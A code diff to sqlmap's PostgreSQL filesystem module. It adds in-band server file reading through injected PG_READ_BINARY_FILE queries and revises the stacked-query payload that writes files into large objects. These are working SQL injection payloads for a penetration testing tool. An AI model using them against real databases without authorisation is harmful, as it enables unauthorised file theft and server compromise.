@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2023 sqlmap developers (https://sqlmap.org/)
+Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -11,6 +11,7 @@ from lib.core.common import randomInt
 from lib.core.compat import xrange
 from lib.core.data import kb
 from lib.core.data import logger
+from lib.core.enums import CHARSET_TYPE
 from lib.core.exception import SqlmapUnsupportedFeatureException
 from lib.core.settings import LOBLKSIZE
 from lib.request import inject
@@ -32,6 +33,15 @@ class Filesystem(GenericFilesystem):
 
         return self.udfEvalCmd(cmd=remoteFile, udfName="sys_fileread")
 
+    def nonStackedReadFile(self, remoteFile):
+        if not kb.bruteMode:
+            infoMsg = "fetching file: '%s'" % remoteFile
+            logger.info(infoMsg)
+
+        # a superuser (or a member of the pg_read_server_files role on PostgreSQL >= 11) can read
+        # files in-band via pg_read_binary_file(), so file reading does not require stacked queries
+        return inject.getValue("ENCODE(PG_READ_BINARY_FILE('%s'),'hex')" % remoteFile, charsetType=CHARSET_TYPE.HEXADECIMAL)
+
     def unionWriteFile(self, localFile, remoteFile, fileType=None, forceCheck=False):
         errMsg = "PostgreSQL does not support file upload with UNION "
         errMsg += "query SQL injection technique"
@@ -46,13 +56,13 @@ class Filesystem(GenericFilesystem):
 
         self.createSupportTbl(self.fileTblName, self.tblField, "text")
 
-        debugMsg = "create a new OID for a large object, it implicitly "
+        debugMsg = "creating a new OID for a large object, which implicitly "
         debugMsg += "adds an entry in the large objects system table"
         logger.debug(debugMsg)
 
         # References:
-        # http://www.postgresql.org/docs/8.3/interactive/largeobjects.html
-        # http://www.postgresql.org/docs/8.3/interactive/lo-funcs.html
+        # https://www.postgresql.org/docs/8.3/interactive/largeobjects.html
+        # https://www.postgresql.org/docs/8.3/interactive/lo-funcs.html
 
         inject.goStacked("SELECT lo_unlink(%d)" % self.oid)
         inject.goStacked("SELECT lo_create(%d)" % self.oid)
@@ -65,7 +75,7 @@ class Filesystem(GenericFilesystem):
             for sqlQuery in sqlQueries:
                 inject.goStacked(sqlQuery)
 
-            inject.goStacked("INSERT INTO pg_largeobject VALUES (%d, %d, DECODE((SELECT %s FROM %s), 'base64'))" % (self.oid, self.page, self.tblField, self.fileTblName))
+            inject.goStacked("INSERT INTO pg_largeobject VALUES (%d, %d, DECODE((SELECT ARRAY_TO_STRING(ARRAY_AGG(%s), '') FROM %s), 'base64'))" % (self.oid, self.page, self.tblField, self.fileTblName))
             inject.goStacked("DELETE FROM %s" % self.fileTblName)
 
             self.page += 1
